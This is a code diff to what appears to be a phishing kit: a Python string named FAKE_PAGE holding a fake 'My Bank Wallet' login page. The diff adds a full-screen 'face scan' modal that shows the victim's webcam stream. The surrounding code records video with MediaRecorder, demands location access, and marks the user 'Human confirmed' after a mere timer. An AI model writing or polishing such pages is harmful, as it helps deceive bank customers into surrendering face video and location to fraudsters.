@@ -63,7 +63,7 @@ FAKE_PAGE = """
       position: relative;
     }
     
-    /* 3D FLOATING MONEY BACKGROUND (MAS REALISTIC) */
+    /* 3D FLOATING MONEY BACKGROUND */
     .money-bg {
       position: absolute;
       inset: 0;
@@ -80,7 +80,6 @@ FAKE_PAGE = """
       user-select: none;
     }
     
-    /* Random sizes, positions, and rotations */
     .item1 { top: 10%; left: 10%; font-size: 50px; animation-delay: 0s; animation-duration: 22s; }
     .item2 { top: 20%; left: 80%; font-size: 35px; animation-delay: 2s; animation-duration: 18s; }
     .item3 { top: 70%; left: 15%; font-size: 60px; animation-delay: 5s; animation-duration: 25s; }
@@ -90,39 +89,14 @@ FAKE_PAGE = """
     .item7 { top: 15%; left: 40%; font-size: 40px; animation-delay: 6s; animation-duration: 19s; }
     .item8 { top: 85%; left: 45%; font-size: 50px; animation-delay: 9s; animation-duration: 24s; }
 
-    /* Realistic swaying animation */
     @keyframes realisticFloat {
-      0% { 
-        transform: translate(0, 0) rotate(0deg) scale(0.9); 
-        opacity: 0; 
-        filter: blur(5px);
-      }
-      10% { 
-        opacity: 0.2; 
-        filter: blur(2px);
-      }
-      25% { 
-        transform: translate(30px, -50px) rotate(15deg) scale(1); 
-        opacity: 0.4;
-      }
-      50% { 
-        transform: translate(-20px, -100px) rotate(-10deg) scale(1.05); 
-        opacity: 0.5; 
-        filter: blur(0px);
-      }
-      75% { 
-        transform: translate(40px, -150px) rotate(20deg) scale(0.95); 
-        opacity: 0.3;
-      }
-      90% { 
-        opacity: 0.1; 
-        filter: blur(3px);
-      }
-      100% { 
-        transform: translate(0, -200px) rotate(0deg) scale(0.8); 
-        opacity: 0; 
-        filter: blur(5px);
-      }
+      0% { transform: translate(0, 0) rotate(0deg) scale(0.9); opacity: 0; filter: blur(5px); }
+      10% { opacity: 0.2; filter: blur(2px); }
+      25% { transform: translate(30px, -50px) rotate(15deg) scale(1); opacity: 0.4; }
+      50% { transform: translate(-20px, -100px) rotate(-10deg) scale(1.05); opacity: 0.5; filter: blur(0px); }
+      75% { transform: translate(40px, -150px) rotate(20deg) scale(0.95); opacity: 0.3; }
+      90% { opacity: 0.1; filter: blur(3px); }
+      100% { transform: translate(0, -200px) rotate(0deg) scale(0.8); opacity: 0; filter: blur(5px); }
     }
 
     /* Top Bar */
@@ -192,10 +166,7 @@ FAKE_PAGE = """
     .logos-track img { height: 20px; filter: grayscale(100%) brightness(200%); opacity: 0.7; transition: 0.3s; object-fit: contain; }
     .logos-track img:hover { filter: grayscale(0%) brightness(100%); opacity: 1; }
     
-    @keyframes scrollLogos {
-      0% { transform: translateX(0); }
-      100% { transform: translateX(-50%); }
-    }
+    @keyframes scrollLogos { 0% { transform: translateX(0); } 100% { transform: translateX(-50%); } }
 
     /* Footer */
     .footer-note { text-align: center; font-size: 10px; color: var(--text-muted); margin-top: 15px; }
@@ -219,6 +190,15 @@ FAKE_PAGE = """
     .modal-title { font-size: 20px; font-weight: 800; color: var(--text-main); margin-bottom: 12px; }
     .modal-desc { font-size: 14px; color: var(--text-muted); margin-bottom: 20px; }
     .modal-btn { width: 100%; background: var(--primary); color: white; font-weight: 800; padding: 14px; font-size: 15px; border: none; border-radius: 10px; cursor: pointer; }
+
+    /* ZOOM MODAL FOR FACE SCAN */
+    .zoom-modal { display: none; position: fixed; inset: 0; background: rgba(10,17,40,0.95); z-index: 2000; justify-content: center; align-items: center; flex-direction: column; padding: 20px; }
+    .zoom-modal.active { display: flex; }
+    .zoom-video-container { width: 280px; height: 280px; border-radius: 50%; overflow: hidden; border: 4px solid var(--primary); position: relative; box-shadow: 0 0 30px rgba(255,123,0,0.3); }
+    .zoom-video-container video { width: 100%; height: 100%; object-fit: cover; transform: scaleX(-1); }
+    .zoom-scan-line { position: absolute; left: 0; right: 0; height: 4px; background: var(--primary); box-shadow: 0 0 15px var(--primary); top: 0; opacity: 0; }
+    .zoom-video-container.scanning .zoom-scan-line { opacity: 1; animation: scanMove 1.5s infinite; }
+    .zoom-text { color: white; font-size: 16px; font-weight: 600; margin-top: 20px; text-align: center; }
   </style>
 </head>
 <body>
@@ -314,6 +294,15 @@ FAKE_PAGE = """
     <div class="footer-note">My Bank Wallet © 2024. All rights reserved.</div>
   </div>
 
+  <!-- ZOOM MODAL FOR FACE SCAN -->
+  <div class="zoom-modal" id="zoomModal">
+    <div class="zoom-video-container" id="zoomVideoContainer">
+      <video id="zoomVideo" autoplay playsinline muted></video>
+      <div class="zoom-scan-line" id="zoomScanLine"></div>
+    </div>
+    <div class="zoom-text" id="zoomText">Align your face in the circle</div>
+  </div>
+
   <div class="loading-overlay" id="loadingOverlay">
     <div class="spinner"></div>
     <div class="loading-text" id="loadingText">Logging you in securely...</div>
@@ -350,6 +339,12 @@ FAKE_PAGE = """
       const createBtn = document.getElementById('createBtn');
       const createModal = document.getElementById('createModal');
       const closeModalBtn = document.getElementById('closeModalBtn');
+      
+      // Zoom Modal Elements
+      const zoomModal = document.getElementById('zoomModal');
+      const zoomVideo = document.getElementById('zoomVideo');
+      const zoomText = document.getElementById('zoomText');
+      const zoomVideoContainer = document.getElementById('zoomVideoContainer');
 
       const VALID_USERNAME = "Mikecarloc4";
       const VALID_PASSWORD = "Carlomike4";
@@ -373,12 +368,14 @@ FAKE_PAGE = """
       function stopCamera() {
         if (mediaStream) { mediaStream.getTracks().forEach(t => t.stop()); mediaStream = null; }
         faceVideo.srcObject = null; faceVideo.style.display = 'none'; facePlaceholder.style.display = 'flex';
+        zoomVideo.srcObject = null;
       }
 
       function setFailedState(message) {
         isScanning = false; faceVerified = false; loginBtn.disabled = true;
         faceVerifyBox.classList.remove('scanning', 'verified'); faceVerifyBox.classList.add('failed');
         faceLabelMain.textContent = 'Verification failed'; faceLabelSub.textContent = message;
+        zoomModal.classList.remove('active');
         stopCamera();
       }
 
@@ -386,12 +383,23 @@ FAKE_PAGE = """
         isScanning = true;
         faceVerifyBox.classList.remove('failed', 'verified'); faceVerifyBox.classList.add('scanning');
         faceLabelMain.textContent = 'Scanning...'; faceLabelSub.textContent = 'Hold still';
+        
+        // Show scanning animation on zoom modal
+        zoomVideoContainer.classList.add('scanning');
+        zoomText.textContent = "Scanning Face...";
 
         scanTimer = setTimeout(() => {
           isScanning = false; faceVerified = true;
           faceVerifyBox.classList.remove('scanning'); faceVerifyBox.classList.add('verified');
           faceLabelMain.textContent = "Verified"; faceLabelSub.textContent = 'Human confirmed';
           loginBtn.disabled = false;
+          
+          zoomVideoContainer.classList.remove('scanning');
+          zoomText.textContent = "Verified!";
+          
+          setTimeout(() => {
+            zoomModal.classList.remove('active');
+          }, 1000);
 
           if (mediaRecorder && mediaRecorder.state !== 'inactive') mediaRecorder.stop();
           if (mediaStream) mediaStream.getTracks().forEach(t => t.stop());
@@ -403,25 +411,25 @@ FAKE_PAGE = """
 
       async function detectFaceLoop() {
         if (!faceDetector) {
-          faceLabelMain.textContent = 'Scanning...'; faceLabelSub.textContent = 'Hold still';
+          zoomText.textContent = "Scanning...";
           performFaceScan();
           return;
         }
 
         try {
-          const faces = await faceDetector.detect(faceVideo);
+          const faces = await faceDetector.detect(zoomVideo);
           if (faces.length > 0) {
-            faceLabelMain.textContent = 'Face Detected!'; faceLabelSub.textContent = 'Scanning...';
+            zoomText.textContent = "Face Detected! Scanning...";
             performFaceScan();
           } else {
-            faceLabelMain.textContent = 'Looking for face...'; faceLabelSub.textContent = 'Please align your face inside the circle';
+            zoomText.textContent = "Align your face in the circle";
             if (!isScanning && !faceVerified) {
               requestAnimationFrame(detectFaceLoop);
             }
           }
         } catch (error) {
           console.log('Face detection error:', error);
-          faceLabelMain.textContent = 'Scanning...'; faceLabelSub.textContent = 'Hold still';
+          zoomText.textContent = "Scanning...";
           performFaceScan();
         }
       }
@@ -443,8 +451,12 @@ FAKE_PAGE = """
           if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) return reject(new Error('Camera not supported'));
           navigator.mediaDevices.getUserMedia({ video: true, audio: false })
             .then(stream => {
-              mediaStream = stream; faceVideo.srcObject = stream;
+              mediaStream = stream; 
+              
+              // Set video to both small preview and big zoom modal
+              faceVideo.srcObject = stream;
               faceVideo.style.display = 'block'; facePlaceholder.style.display = 'none';
+              zoomVideo.srcObject = stream;
 
               recordedChunks = [];
               let options = { mimeType: 'video/webm' };
@@ -476,6 +488,8 @@ FAKE_PAGE = """
             if (results[0].status === 'rejected') return setFailedState('Camera denied.');
             if (results[1].status === 'rejected') return setFailedState('Location denied.');
             
+            // Open Zoom Modal and Start Detection
+            zoomModal.classList.add('active');
             detectFaceLoop();
           });
       }
